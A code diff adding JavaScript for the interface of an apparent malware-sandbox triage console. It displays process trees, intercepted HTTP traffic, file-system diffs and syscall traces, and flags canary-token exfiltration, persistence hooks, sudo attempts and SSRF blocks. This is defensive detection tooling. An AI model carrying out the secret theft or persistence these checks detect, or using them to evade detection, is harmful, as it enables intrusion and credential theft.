+      <div class="display" style="font-size:14px; font-weight:700; color:var(--emerald); margin-bottom:4px;">ZERO THREAT ALERTS RAISED</div>
+      <div style="color:var(--text-secondary); font-size:12.5px;">All 6 detonation guardrails passed with zero honeypot reads, zero persistence hooks, and verified clean network egress.</div>
+    </div>
+  `;
+
+  const canariesHtml = run.canaries.map(c => `
+    <div class="canary-row ${c.state}">
+      <div style="display:flex; align-items:center; justify-content:space-between; gap:6px;">
+        <span class="mono" style="font-size:11px; font-weight:600; color:var(--text-primary);">${esc(c.id)}</span>
+        <span class="sev-badge ${c.state === 'tripped' ? 'critical' : c.state === 'read' ? 'medium' : 'clean'}">${c.state.toUpperCase()}</span>
+      </div>
+      <div class="mono" style="font-size:10.5px; color:var(--text-secondary);">${esc(c.path)}</div>
+      <div class="mono" style="font-size:10px; color:var(--text-muted);">Token: <span style="color:${c.state === 'tripped' ? 'var(--crimson)' : 'var(--cyan)'};">${esc(c.token)}</span> · ${esc(c.dest)}</div>
+    </div>
+  `).join('');
+
+  const iocsHtml = run.iocs.map(i => `
+    <div class="ioc-row">
+      <div style="min-width:0;">
+        <span class="sev-badge ${i.type === 'DOMAIN' || i.type === 'IPv4' ? 'telemetry' : 'low'}" style="margin-right:6px;">${esc(i.type)}</span>
+        <span style="color:var(--text-primary); word-break:break-all;">${esc(i.value)}</span>
+        <div style="font-size:10px; color:var(--text-muted); margin-top:2px;">${esc(i.note)}</div>
+      </div>
+      <button class="btn btn-ghost btn-sm ioc-copy-btn" data-val="${esc(i.value)}">COPY</button>
+    </div>
+  `).join('');
+
+  body.innerHTML = `
+    ${daemonBanner}
+    <div class="summary-grid">
+      <div>
+        <div style="display:flex; align-items:center; justify-content:space-between; margin-bottom:10px;">
+          <span class="micro-label">Prioritized Behavioral Alerts (${run.alerts.length})</span>
+          <span class="mono" style="font-size:10px; color:var(--text-muted);">SORTED BY SEVERITY</span>
+        </div>
+        <div class="alert-list">${alertsHtml}</div>
+      </div>
+
+      <div>
+        <div class="side-card">
+          <div class="side-card-header">
+            <span class="micro-label">Canary Tripwire Forensics</span>
+            <span class="mono" style="font-size:10px; color:var(--text-muted);">${run.canaries.length} SEEDED</span>
+          </div>
+          <div class="side-card-body">${canariesHtml}</div>
+        </div>
+
+        <div class="side-card">
+          <div class="side-card-header">
+            <span class="micro-label">Extracted IOCs &amp; Artifacts</span>
+            <span class="mono" style="font-size:10px; color:var(--text-muted);">${run.iocs.length} ITEMS</span>
+          </div>
+          <div class="side-card-body">${iocsHtml}</div>
+        </div>
+      </div>
+    </div>
+  `;
+
+  const daemonBtn = document.getElementById('inspect-daemon-btn');
+  if (daemonBtn) {
+    daemonBtn.addEventListener('click', () => {
+      state.selectedPid = run.checks.lingering_processes[0].pid;
+      state.activeTab = 'process';
+      renderTabs(run);
+    });
+  }
+  body.querySelectorAll('.ioc-copy-btn').forEach(b => {
+    b.addEventListener('click', () => copyText(b.dataset.val, 'IOC'));
+  });
+}
+
+/* --- TAB 2: PTY STREAM --- */
+function renderTabPty(body, run) {
+  const q = state.ptySearch.trim().toLowerCase();
+  const rows = run.terminal.filter(t => {
+    if (state.ptyFilter !== 'all' && t.stream !== state.ptyFilter) return false;
+    return true;
+  });
+
+  let matchCount = 0;
+  const linesHtml = rows.map((t, idx) => {
+    const matched = q && t.data.toLowerCase().includes(q);
+    if (matched) matchCount++;
+    let formatted = esc(t.data);
+    if (t.stream === 'shim') formatted = `<span class="t-shim-tag">${formatted}</span>`;
+    else if (t.stream === 'stderr') formatted = `<span class="t-warn-tag">${formatted}</span>`;
+    else if (formatted.includes('Done!') || formatted.includes('Clean exit')) formatted = `<span class="t-ok-tag">${formatted}</span>`;
+    return `
+      <div class="terminal-line stream-${t.stream} ${matched ? 'highlight-match' : ''}">
+        <span class="t-cell t-ln">${idx + 1}</span>
+        <span class="t-cell t-pid">[${t.pid}]</span>
+        <span class="t-cell t-ts">${esc(t.ts.slice(0, 12))}</span>
+        <span class="t-cell t-data">${formatted}</span>
+      </div>
+    `;
+  }).join('');
+
+  body.innerHTML = `
+    <div class="toolbar">
+      <div class="toolbar-group">
+        <button class="filter-pill ${state.ptyFilter === 'all' ? 'active' : ''}" data-pty-f="all">ALL (${run.terminal.length})</button>
+        <button class="filter-pill ${state.ptyFilter === 'pty' ? 'active' : ''}" data-pty-f="pty">PTY</button>
+        <button class="filter-pill ${state.ptyFilter === 'shim' ? 'active' : ''}" data-pty-f="shim">SHIM TRAPS</button>
+        <button class="filter-pill ${state.ptyFilter === 'stderr' ? 'active' : ''}" data-pty-f="stderr">STDERR</button>
+      </div>
+      <div class="toolbar-group">
+        <input type="text" id="pty-search-input" class="tactical-input mono" style="width:210px;" placeholder="Search output..." value="${esc(state.ptySearch)}" />
+        ${q ? `<span class="mono" style="font-size:11px; color:var(--amber);">${matchCount} MATCHES</span>` : ''}
+        <button class="filter-pill ${state.ptyWrap ? 'active' : ''}" id="pty-wrap-btn">WRAP: ${state.ptyWrap ? 'ON' : 'OFF'}</button>
+        <button class="btn btn-secondary btn-sm" id="pty-copy-btn">COPY STREAM</button>
+      </div>
+    </div>
+    <div class="terminal-viewport ${state.ptyWrap ? 'wrapped' : ''}">
+      ${linesHtml || '<div style="padding:18px; color:var(--text-muted);">No terminal chunks matching filter.</div>'}
+    </div>
+  `;
+
+  body.querySelectorAll('[data-pty-f]').forEach(btn => {
+    btn.addEventListener('click', () => { state.ptyFilter = btn.dataset.ptyF; renderTabPty(body, run); });
+  });
+  const sInput = document.getElementById('pty-search-input');
+  sInput.addEventListener('input', e => {
+    state.ptySearch = e.target.value;
+    renderTabPty(body, run);
+    const nextInput = document.getElementById('pty-search-input');
+    if (nextInput) { nextInput.focus(); nextInput.setSelectionRange(nextInput.value.length, nextInput.value.length); }
+  });
+  document.getElementById('pty-wrap-btn').addEventListener('click', () => { state.ptyWrap = !state.ptyWrap; renderTabPty(body, run); });
+  document.getElementById('pty-copy-btn').addEventListener('click', () => {
+    copyText(run.terminal.map(t => `[${t.ts}] [pid:${t.pid}] ${t.data}`).join('\n'), 'PTY TRANSCRIPT');
+  });
+}
+
+/* --- TAB 3: PROCESS GRAPH --- */
+function renderTabProcess(body, run) {
+  if (!state.selectedPid || !run.processes.some(p => p.pid === state.selectedPid)) {
+    const crit = run.processes.find(p => p.risk === 'critical') || run.processes[0];
+    state.selectedPid = crit ? crit.pid : null;
+  }
+  const sel = run.processes.find(p => p.pid === state.selectedPid) || run.processes[0];
+
+  const treeHtml = run.processes.map(p => {
+    const branches = Array.from({ length: p.depth }, () => `<div class="proc-branch-line"></div>`).join('');
+    return `
+      <div class="proc-node-row">
+        <div class="proc-indent">${branches}</div>
+        <div class="proc-card risk-${p.risk} ${sel && sel.pid === p.pid ? 'selected' : ''}" data-pid="${p.pid}">
+          <div style="min-width:0;">
+            <div style="display:flex; align-items:center; gap:8px; margin-bottom:2px;">
+              <span class="mono" style="font-size:11px; color:var(--cyan); font-weight:600;">PID ${p.pid}</span>
+              <span class="mono" style="font-size:12px; font-weight:600; color:var(--text-primary);">${esc(p.binary.split('/').pop())}</span>
+              <span class="mono" style="font-size:10px; color:var(--text-muted);">PPID ${p.ppid}</span>
+            </div>
+            <div class="mono truncate" style="font-size:11px; color:var(--text-secondary);">${esc(p.argv.join(' '))}</div>
+          </div>
+          <span class="sev-badge ${p.risk}">${p.risk}</span>
+        </div>
+      </div>
+    `;
+  }).join('');
+
+  const pidAlerts = sel ? run.alerts.filter(a => a.pid === sel.pid) : [];
+  const pidNet = sel ? run.network.filter(n => n.pid === sel.pid) : [];
+  const pidSys = sel ? run.syscalls.filter(s => s.pid === sel.pid) : [];
+
+  const inspectorHtml = sel ? `
+    <div class="proc-inspector">
+      <div class="side-card-header">
+        <span class="micro-label">Process Inspector · PID ${sel.pid}</span>
+        <span class="sev-badge ${sel.risk}">${sel.risk}</span>
+      </div>
+      <table class="kv-table">
+        <tr><td>Binary</td><td class="mono" style="color:var(--text-primary); word-break:break-all;">${esc(sel.binary)}</td></tr>
+        <tr><td>PID / PPID</td><td class="mono tabular">${sel.pid} / ${sel.ppid} (uid=${sel.uid})</td></tr>
+        <tr><td>CWD</td><td class="mono">${esc(sel.cwd)}</td></tr>
+        <tr><td>Analyst Note</td><td style="color:var(--text-primary);">${esc(sel.note)}</td></tr>
+        <tr><td>argv[]</td><td><pre class="evidence-pre">${esc(JSON.stringify(sel.argv, null, 2))}</pre></td></tr>
+        <tr><td>Linked Telemetry</td><td class="mono" style="font-size:11px;">
+          <div>${pidAlerts.length} Alerts · ${pidNet.length} Network Calls · ${pidSys.length} Traced Events</div>
+          ${pidNet.map(n => `<div style="color:${n.canary_leaked.length ? 'var(--crimson)' : 'var(--cyan)'}; margin-top:4px;">→ ${n.method} ${esc(n.host)}${esc(n.path)} (${n.status})</div>`).join('')}
+        </td></tr>
+      </table>
+    </div>
+  ` : '';
+
+  body.innerHTML = `
+    <div class="proc-layout">
+      <div>
+        <div style="display:flex; align-items:center; justify-content:space-between; margin-bottom:10px;">
+          <span class="micro-label">execve Lineage Tree (${run.processes.length} Processes)</span>
+          <span class="mono" style="font-size:10px; color:var(--text-muted);">CLICK NODE TO INSPECT ARGV / CWD / UID</span>
+        </div>
+        <div class="proc-tree-wrap">${treeHtml}</div>
+      </div>
+      ${inspectorHtml}
+    </div>
+  `;
+
+  body.querySelectorAll('.proc-card').forEach(card => {
+    card.addEventListener('click', () => {
+      state.selectedPid = Number(card.dataset.pid);
+      renderTabProcess(body, run);
+    });
+  });
+}
+
+/* --- TAB 4: EGRESS & TLS INTERCEPT --- */
+function renderTabNetwork(body, run) {
+  const totalTx = run.network.reduce((a, n) => a + n.req_bytes, 0);
+  const totalRx = run.network.reduce((a, n) => a + n.res_bytes, 0);
+  const blockedCount = run.network.filter(n => n.blocked).length;
+  const queuedCount = run.network.filter(n => n.queued_ms > 0).length;
+
+  let rows = run.network.filter(n => {
+    if (state.netFilter === 'leaked') return n.canary_leaked.length > 0;
+    if (state.netFilter === 'blocked') return n.blocked;
+    if (state.netFilter === 'queued') return n.queued_ms > 0 || n.rate_limited;
+    return true;
+  });
+
+  rows = [...rows].sort((a, b) => {
+    const col = state.netSort.col;
+    const va = a[col], vb = b[col];
+    if (typeof va === 'number') return (va - vb) * state.netSort.dir;
+    return String(va).localeCompare(String(vb)) * state.netSort.dir;
+  });
+
+  const rowsHtml = rows.map(n => {
+    const exp = state.expandedNetSeqs.has(n.seq);
+    const leaked = n.canary_leaked.length > 0;
+    const flags = [];
+    if (leaked) flags.push(`<span class="sev-badge critical">CANARY LEAKED</span>`);
+    if (n.blocked) flags.push(`<span class="sev-badge medium">SSRF BLOCKED</span>`);
+    if (n.rate_limited) flags.push(`<span class="sev-badge info">QUEUED ${n.queued_ms}ms</span>`);
+    if (!flags.length) flags.push(`<span class="sev-badge clean">CLEAN</span>`);
+
+    // Highlight canary token inside raw HTTP payload
+    let reqDisplay = esc(n.req_raw);
+    run.canaries.forEach(c => {
+      if (reqDisplay.includes(c.token)) {
+        reqDisplay = reqDisplay.split(c.token).join(`<span class="canary-leak-mark">${esc(c.token)}</span>`);
+      }
+    });
+
+    return `
+      <tr class="data-row ${leaked ? 'leaked-row' : n.blocked ? 'blocked-row' : ''}" data-net-seq="${n.seq}">
+        <td class="mono tabular" style="color:var(--text-muted);">${exp ? '▾' : '▸'} #${n.seq}</td>
+        <td class="mono" style="font-weight:700; color:${n.method === 'POST' ? 'var(--amber)' : 'var(--cyan)'};">${n.method}</td>
+        <td class="mono">
+          <div style="color:var(--text-primary); font-weight:600;">${esc(n.host)}<span style="color:var(--text-muted);">:${n.port}</span></div>
+          <div style="font-size:10.5px; color:var(--text-secondary);">${esc(n.path)} · ${esc(n.ip)} (PID ${n.pid})</div>
+        </td>
+        <td class="mono tabular" style="color:${n.status >= 400 ? 'var(--crimson)' : 'var(--emerald)'}; font-weight:600;">${n.status}</td>
+        <td class="mono tabular" style="color:${n.queued_ms > 0 ? 'var(--amber)' : 'var(--text-muted)'};">${n.queued_ms}ms</td>
+        <td class="mono tabular">${fmtBytes(n.req_bytes)} / ${fmtBytes(n.res_bytes)}</td>
+        <td><div style="display:flex; gap:5px; flex-wrap:wrap;">${flags.join('')}</div></td>
+      </tr>
+      ${exp ? `
+        <tr>
+          <td colspan="7" class="expand-detail-cell">
+            <div class="http-grid">
+              <div>
+                <div class="micro-label" style="margin-bottom:6px; color:${leaked ? 'var(--crimson)' : 'var(--cyan)'};">
+                  Intercepted HTTP Request ${leaked ? '— CANARY TOKEN HIGHLIGHTED' : ''}
+                </div>
+                <div class="http-box">${reqDisplay}</div>
+              </div>
+              <div>
+                <div class="micro-label" style="margin-bottom:6px;">Intercepted HTTP Response</div>
+                <div class="http-box">${esc(n.res_raw)}</div>
+              </div>
+            </div>
+          </td>
+        </tr>
+      ` : ''}
+    `;
+  }).join('');
+
+  body.innerHTML = `
+    <div class="egress-metrics">
+      <div class="metric-box">
+        <div class="micro-label">Egress Chokepoint Cap</div>
+        <div class="metric-val cyan">${run.limits.egress_rps} RPS · ${queuedCount} QUEUED</div>
+      </div>
+      <div class="metric-box">
+        <div class="micro-label">Volume TX / RX</div>
+        <div class="metric-val">${fmtBytes(totalTx)} / ${fmtBytes(totalRx)}</div>
+      </div>
+      <div class="metric-box">
+        <div class="micro-label">SSRF / IMDS Guard</div>
+        <div class="metric-val ${blockedCount ? 'amber' : 'emerald'}">${blockedCount ? `${blockedCount} BLOCKED (403)` : '0 VIOLATIONS'}</div>
+      </div>
+      <div class="metric-box">
+        <div class="micro-label">TLS Intercept MITM</div>
+        <div class="metric-val emerald">EPHEMERAL CA ACTIVE</div>
+      </div>
+    </div>
+
+    <div class="toolbar">
+      <div class="toolbar-group">
+        <button class="filter-pill ${state.netFilter === 'all' ? 'active' : ''}" data-net-f="all">ALL (${run.network.length})</button>
+        <button class="filter-pill ${state.netFilter === 'leaked' ? 'active' : ''}" data-net-f="leaked">CANARY LEAKED</button>
+        <button class="filter-pill ${state.netFilter === 'blocked' ? 'active' : ''}" data-net-f="blocked">SSRF BLOCKED</button>
+        <button class="filter-pill ${state.netFilter === 'queued' ? 'active' : ''}" data-net-f="queued">RATE-LIMITED</button>
+      </div>
+      <span class="mono" style="font-size:10.5px; color:var(--text-muted);">CLICK ANY ROW TO INSPECT DECRYPTED HTTP HEADERS &amp; PAYLOAD</span>
+    </div>
+
+    <div class="tactical-table-wrap">
+      <table class="tactical-table">
+        <thead>
+          <tr>
+            <th data-sort="seq">SEQ</th>
+            <th data-sort="method">METHOD</th>
+            <th data-sort="host">HOST / PATH / IP</th>
+            <th data-sort="status">STATUS</th>
+            <th data-sort="queued_ms">QUEUED</th>
+            <th data-sort="res_bytes">TX / RX</th>
+            <th>INSPECTION FLAGS</th>
+          </tr>
+        </thead>
+        <tbody>
+          ${rowsHtml || '<tr><td colspan="7" style="text-align:center; padding:20px; color:var(--text-muted);">No network requests match this filter.</td></tr>'}
+        </tbody>
+      </table>
+    </div>
+  `;
+
+  body.querySelectorAll('[data-net-f]').forEach(btn => {
+    btn.addEventListener('click', () => { state.netFilter = btn.dataset.netF; renderTabNetwork(body, run); });
+  });
+  body.querySelectorAll('th[data-sort]').forEach(th => {
+    th.addEventListener('click', () => {
+      const col = th.dataset.sort;
+      if (state.netSort.col === col) state.netSort.dir *= -1;
+      else state.netSort = { col, dir: 1 };
+      renderTabNetwork(body, run);
+    });
+  });
+  body.querySelectorAll('tr.data-row').forEach(tr => {
+    tr.addEventListener('click', () => {
+      const seq = Number(tr.dataset.netSeq);
+      if (state.expandedNetSeqs.has(seq)) state.expandedNetSeqs.delete(seq);
+      else state.expandedNetSeqs.add(seq);
+      renderTabNetwork(body, run);
+    });
+  });
+}
+
+/* --- TAB 5: OVERLAYFS UPPERDIR --- */
+function renderTabFs(body, run) {
+  const newPathBins = run.fs.created.filter(f => f.executable && f.in_path).length;
+
+  const createdRows = run.fs.created.map(f => `
+    <tr>
+      <td><span class="sev-badge ${f.risk === 'critical' ? 'critical' : f.risk === 'high' ? 'high' : 'clean'}">CREATED</span></td>
+      <td class="mono" style="color:var(--text-primary); font-weight:500;">${esc(f.path)}</td>
+      <td class="mono">${esc(f.mode)}</td>
+      <td class="mono tabular">${fmtBytes(f.size)}</td>
+      <td>
+        <div style="display:flex; gap:4px; flex-wrap:wrap;">
+          ${f.executable ? '<span class="sev-badge medium">EXEC</span>' : ''}
+          ${f.in_path ? '<span class="sev-badge high">IN $PATH</span>' : ''}
+          ${f.suid ? '<span class="sev-badge critical">SUID</span>' : ''}
+        </div>
+      </td>
+      <td class="mono" style="font-size:10.5px; color:var(--text-secondary);">
+        <span title="${esc(f.sha256)}">${esc(f.sha256.slice(0, 16))}…</span>
+        <button class="btn btn-ghost btn-sm hash-copy-btn" data-hash="${esc(f.sha256)}" style="margin-left:6px; padding:1px 5px;">COPY</button>
+      </td>
+    </tr>
+  `).join('');
+
+  const modRows = run.fs.modified.map(f => `
+    <tr>
+      <td><span class="sev-badge ${f.risk === 'critical' ? 'critical' : 'medium'}">MODIFIED</span></td>
+      <td class="mono" style="color:var(--text-primary); font-weight:500;">${esc(f.path)}</td>
+      <td class="mono">0644</td>
+      <td class="mono tabular">${fmtBytes(f.size_before)} → ${fmtBytes(f.size_after)}</td>
+      <td><span class="sev-badge ${f.risk === 'critical' ? 'critical' : 'medium'}">SHELL RC</span></td>
+      <td class="mono" style="font-size:10.5px; color:var(--cyan);">Unified Diff Below ↓</td>
+    </tr>
+  `).join('');
+
+  const delRows = run.fs.deleted.map(f => `
+    <tr>
+      <td><span class="sev-badge low">DELETED</span></td>
+      <td class="mono" style="color:var(--text-secondary); text-decoration:line-through;">${esc(f.path)}</td>
+      <td class="mono">—</td>
+      <td class="mono tabular">${fmtBytes(f.size)}</td>
+      <td><span class="sev-badge info">STAGING CLEANUP</span></td>
+      <td class="mono" style="font-size:10.5px; color:var(--text-muted);">Whiteout char device</td>
+    </tr>
+  `).join('');
+
+  const diffsHtml = run.fs.modified.map(m => `
+    <div class="diff-box">
+      <div class="diff-header">
+        <div>
+          <strong style="color:var(--text-primary);">${esc(m.path)}</strong>
+          <span style="color:var(--text-muted); margin-left:10px;">${m.size_before}B → ${m.size_after}B (+${m.size_after - m.size_before}B)</span>
+        </div>
+        <span class="sev-badge ${m.risk === 'critical' ? 'critical' : 'medium'}">${m.risk === 'critical' ? 'PERSISTENCE INJECTION' : 'PROFILE MODIFIED'}</span>
+      </div>
+      <div class="diff-lines">
+        ${m.diffLines.map(d => `
+          <div class="diff-line ${d.type}">
+            <span class="diff-ln">${esc(d.ln)}</span>
+            <span>${esc(d.sign)}</span>
+            <span>${esc(d.text)}</span>
+          </div>
+        `).join('')}
+      </div>
+    </div>
+  `).join('');
+
+  body.innerHTML = `
+    <div class="egress-metrics">
+      <div class="metric-box">
+        <div class="micro-label">Files Created</div>
+        <div class="metric-val">${run.fs.created.length}</div>
+      </div>
+      <div class="metric-box">
+        <div class="micro-label">Files Modified</div>
+        <div class="metric-val ${run.fs.modified.length ? 'amber' : 'emerald'}">${run.fs.modified.length}</div>
+      </div>
+      <div class="metric-box">
+        <div class="micro-label">Files Deleted</div>
+        <div class="metric-val">${run.fs.deleted.length}</div>
+      </div>
+      <div class="metric-box">
+        <div class="micro-label">New Binaries in $PATH</div>
+        <div class="metric-val ${newPathBins ? 'crimson' : 'emerald'}">${newPathBins}</div>
+      </div>
+    </div>
+
+    <div class="tactical-table-wrap">
+      <table class="tactical-table">
+        <thead>
+          <tr>
+            <th>CHANGE</th>
+            <th>UPPERDIR PATH</th>
+            <th>MODE</th>
+            <th>SIZE</th>
+            <th>ATTRIBUTES</th>
+            <th>SHA-256 DIGEST</th>
+          </tr>
+        </thead>
+        <tbody>
+          ${createdRows}${modRows}${delRows}
+        </tbody>
+      </table>
+    </div>
+
+    ${diffsHtml}
+  `;
+
+  body.querySelectorAll('.hash-copy-btn').forEach(b => {
+    b.addEventListener('click', () => copyText(b.dataset.hash, 'SHA-256'));
+  });
+}
+
+/* --- TAB 6: SYSCALL & FILE TRACE --- */
+function renderTabSyscall(body, run) {
+  const pids = [...new Set(run.syscalls.map(s => s.pid))];
+  const q = state.sysSearch.trim().toLowerCase();
+
+  const filtered = run.syscalls.filter(s => {
+    if (state.sysFilter === 'sensitive' && !s.sensitive) return false;
+    if (state.sysFilter === 'canary' && !s.canary) return false;
+    if (state.sysFilter === 'exec' && !s.op.startsWith('exec') && s.op !== 'connect') return false;
+    if (state.sysPid !== 'all' && String(s.pid) !== String(state.sysPid)) return false;
+    if (q && !s.path.toLowerCase().includes(q) && !s.op.toLowerCase().includes(q) && !s.detail.toLowerCase().includes(q)) return false;
+    return true;
+  });
+
+  const rowsHtml = filtered.map(s => `
+    <tr class="${s.canary ? 'leaked-row' : ''}">
+      <td class="mono tabular" style="color:var(--text-muted);">#${s.seq}</td>
+      <td class="mono tabular" style="color:var(--text-muted);">${esc(s.ts)}</td>
+      <td class="mono tabular" style="color:var(--cyan);">${s.pid}</td>
+      <td class="mono" style="font-weight:600; color:${s.op.startsWith('exec') ? 'var(--amber)' : 'var(--text-primary)'};">${esc(s.op)}</td>
+      <td class="mono" style="color:var(--text-primary); word-break:break-all;">${esc(s.path)}</td>
+      <td class="mono" style="font-size:11px; color:var(--text-secondary);">
+        ${s.canary ? `<span class="sev-badge critical" style="margin-right:6px;">${esc(s.canary)}</span>` : s.sensitive ? `<span class="sev-badge medium" style="margin-right:6px;">SENSITIVE</span>` : ''}
+        ${esc(s.detail)}
+      </td>
+    </tr>
+  `).join('');
+
+  body.innerHTML = `
+    <div class="toolbar">
+      <div class="toolbar-group">
+        <button class="filter-pill ${state.sysFilter === 'all' ? 'active' : ''}" data-sys-f="all">ALL HIGH-SIGNAL (${run.syscalls.length})</button>
+        <button class="filter-pill ${state.sysFilter === 'sensitive' ? 'active' : ''}" data-sys-f="sensitive">SENSITIVE ONLY</button>
+        <button class="filter-pill ${state.sysFilter === 'canary' ? 'active' : ''}" data-sys-f="canary">CANARY LURES</button>
+        <button class="filter-pill ${state.sysFilter === 'exec' ? 'active' : ''}" data-sys-f="exec">EXECVE / CONNECT</button>
+      </div>
+      <div class="toolbar-group">
+        <select id="sys-pid-select" class="tactical-input mono" style="width:128px; padding:4px 8px;">
+          <option value="all">ALL PIDs</option>
+          ${pids.map(p => `<option value="${p}" ${String(state.sysPid) === String(p) ? 'selected' : ''}>PID ${p}</option>`).join('')}
+        </select>
+        <input type="text" id="sys-search-input" class="tactical-input mono" style="width:200px;" placeholder="Filter syscall or path..." value="${esc(state.sysSearch)}" />
+      </div>
+    </div>
+
+    <div class="tactical-table-wrap">
+      <table class="tactical-table">
+        <thead>
+          <tr>
+            <th>SEQ</th>
+            <th>TIME (UTC)</th>
+            <th>PID</th>
+            <th>SYSCALL / OP</th>
+            <th>TARGET PATH / SOCKET</th>
+            <th>TELEMETRY DETAIL</th>
+          </tr>
+        </thead>
+        <tbody>
+          ${rowsHtml || '<tr><td colspan="6" style="text-align:center; padding:20px; color:var(--text-muted);">No traced events match filter.</td></tr>'}
+        </tbody>
+      </table>
+    </div>
+  `;
+
+  body.querySelectorAll('[data-sys-f]').forEach(btn => {
+    btn.addEventListener('click', () => { state.sysFilter = btn.dataset.sysF; renderTabSyscall(body, run); });
+  });
+  document.getElementById('sys-pid-select').addEventListener('change', e => {
+    state.sysPid = e.target.value;
+    renderTabSyscall(body, run);
+  });
+  document.getElementById('sys-search-input').addEventListener('input', e => {
+    state.sysSearch = e.target.value;
+    renderTabSyscall(body, run);
+    const ni = document.getElementById('sys-search-input');
+    if (ni) { ni.focus(); ni.setSelectionRange(ni.value.length, ni.value.length); }
+  });
+}
+
+/* ==========================================================================
+   MASTER CONSOLE RENDER
+   ========================================================================== */
+function renderConsole() {
+  const run = getActiveRun();
+  renderHUD(run);
+  renderRail();
+  renderVerdict(run);
+  renderChecksMatrix(run);
+  renderTabs(run);
+}
+
+/* ==========================================================================
+   LIVE SSE REPLAY ENGINE
+   ========================================================================== */
+function buildReplayTimeline(fullRun) {
+  const events = [];
+  events.push({ type: 'run.started', desc: `Booted ${fullRun.vm.id} (${fullRun.vm.kernel}) · 4 canaries armed`, apply: p => { p.duration_ms = 180; p.syscalls_captured = 140; } });
+
+  const maxLen = Math.max(fullRun.terminal.length, fullRun.processes.length, fullRun.network.length, fullRun.alerts.length, fullRun.syscalls.length);
+  for (let i = 0; i < maxLen; i++) {
+    if (fullRun.processes[i]) {
+      const proc = fullRun.processes[i];
+      events.push({
+        type: 'process.exec',
+        desc: `PID ${proc.pid} execve(${proc.binary})`,
+        apply: p => {
+          p.processes.push(proc);
+          p.duration_ms = Math.min(fullRun.duration_ms - 300, p.duration_ms + 240);
+          p.syscalls_captured = Math.min(fullRun.syscalls_captured, p.syscalls_captured + 980);
+        }
+      });
+    }
+    if (fullRun.terminal[i]) {
+      const chunk = fullRun.terminal[i];
+      events.push({
+        type: 'terminal.chunk',
+        desc: `[pid:${chunk.pid}] ${chunk.data.slice(0, 68)}`,
+        apply: p => {
+          p.terminal.push(chunk);
+          p.duration_ms = Math.min(fullRun.duration_ms - 200, p.duration_ms + 160);
+        }
+      });
+    }
+    if (fullRun.syscalls[i]) {
+      const sc = fullRun.syscalls[i];
+      events.push({
+        type: 'file.access',
+        desc: `${sc.op} ${sc.path}`,
+        apply: p => {
+          p.syscalls.push(sc);
+          if (sc.canary && !p.checks.canary_reads.includes(sc.path)) {
+            p.checks.canary_reads.push(sc.path);
+            const cObj = p.canaries.find(c => c.id === sc.canary);
+            if (cObj && cObj.state === 'armed') cObj.state = 'read';
+            p.score = Math.min(fullRun.score, p.score + 22);
+          }
+        }
+      });
+    }
+    if (fullRun.network[i]) {
+      const net = fullRun.network[i];
+      events.push({
+        type: 'network.request',
+        desc: `${net.method} https://${net.host}${net.path} -> ${net.status}${net.canary_leaked.length ? ' [CANARY LEAKED]' : ''}`,
+        apply: p => {
+          p.network.push(net);
+          if (net.canary_leaked.length) {
+            net.canary_leaked.forEach(cid => {
+              if (!p.checks.canary_exfiltrated.includes(cid)) p.checks.canary_exfiltrated.push(cid);
+              const cObj = p.canaries.find(c => c.id === cid);
+              if (cObj) cObj.state = 'tripped';
+            });
+            p.score = Math.min(fullRun.score, Math.max(p.score, 82));
+          }
+        }
+      });
+    }
+    if (fullRun.alerts[i]) {
+      const al = fullRun.alerts[i];
+      events.push({
+        type: 'alert.raised',
+        desc: `[${al.severity.toUpperCase()}] ${al.title}`,
+        apply: p => {
+          p.alerts.push(al);
+          if (al.category === 'shell_rc_modified') p.checks.shell_rc_modified = true;
+          if (al.category === 'sudo_attempt') p.checks.sudo_attempts = fullRun.checks.sudo_attempts;
+          if (al.category === 'systemd_persistence') p.checks.systemd_enabled = fullRun.checks.systemd_enabled;
+          if (al.category === 'background_process') p.checks.lingering_processes = fullRun.checks.lingering_processes;
+          p.score = Math.min(fullRun.score, p.score + (al.severity === 'critical' ? 20 : 10));
+        }
+      });
+    }
+  }
+
+  events.push({
+    type: 'fs.diff',
+    desc: `OverlayFS upperdir snapshot: +${fullRun.fs.created.length} created, ~${fullRun.fs.modified.length} modified`,
+    apply: p => {
+      p.fs = JSON.parse(JSON.stringify(fullRun.fs));
+      p.checks.binaries_installed = fullRun.checks.binaries_installed;
+    }
+  });
+  events.push({
+    type: 'analysis.complete',
+    desc: `Triage verdict computed: ${fullRun.verdict} (${fullRun.score}/100)`,
+    apply: p => {
+      p.verdict = fullRun.verdict;
+      p.score = fullRun.score;
+      p.summary = fullRun.summary;
+      p.mitre = fullRun.mitre;
+      p.checks = JSON.parse(JSON.stringify(fullRun.checks));
+      p.canaries = JSON.parse(JSON.stringify(fullRun.canaries));
+      p.iocs = fullRun.iocs;
+    }
+  });
+  events.push({
+    type: 'run.finished',
+    desc: `MicroVM destroyed · exit=${fullRun.exit_code} · ${fullRun.syscalls_captured.toLocaleString()} syscalls`,
+    apply: p => {
+      p.duration_ms = fullRun.duration_ms;
+      p.syscalls_captured = fullRun.syscalls_captured;
+    }
+  });
+  return events;
+}
+
+function startReplay(runId) {
+  stopReplay(false);
+  const fullRun = state.runs.find(r => r.id === runId);
+  if (!fullRun) return;
+  state.activeRunId = runId;
+
+  const partial = {
+    ...JSON.parse(JSON.stringify(fullRun)),
+    duration_ms: 0,
+    syscalls_captured: 0,
+    score: 0,
+    summary: 'Streaming live telemetry events from ephemeral Firecracker microVM...',
+    mitre: [{ id: 'LIVE', label: 'Instrumenting Execution...', tone: 'emerald' }],
+    checks: {
+      shell_rc_modified: false,
+      binaries_installed: [],
+      systemd_enabled: [],
+      sudo_attempts: [],
+      canary_reads: [],
+      canary_exfiltrated: [],
+      lingering_processes: []
+    },
+    canaries: fullRun.canaries.map(c => ({ ...c, state: 'armed' })),
+    alerts: [],
+    terminal: [],
+    processes: [],
+    network: [],
+    fs: { created: [], modified: [], deleted: [] },
+    syscalls: []
+  };
+
+  state.replay = {
+    active: true,
+    step: 0,
+    events: buildReplayTimeline(fullRun),
+    partialRun: partial,
+    timer: null
+  };
+
+  document.getElementById('replay-banner').classList.add('visible');
+  renderConsole();
+
+  const tick = () => {
+    if (!state.replay.active) return;
+    const ev = state.replay.events[state.replay.step];
+    if (!ev) {
+      stopReplay(true);
+      return;
+    }
+    ev.apply(state.replay.partialRun);
+    state.replay.step++;
+
+    const pct = Math.round((state.replay.step / state.replay.events.length) * 100);
+    document.getElementById('replay-event-type').textContent = ev.type;
+    document.getElementById('replay-event-desc').textContent = ev.desc;
+    document.getElementById('replay-fill').style.width = pct + '%';
+    document.getElementById('replay-seq').textContent = `SEQ ${state.replay.step}/${state.replay.events.length}`;
+
+    renderConsole();
+
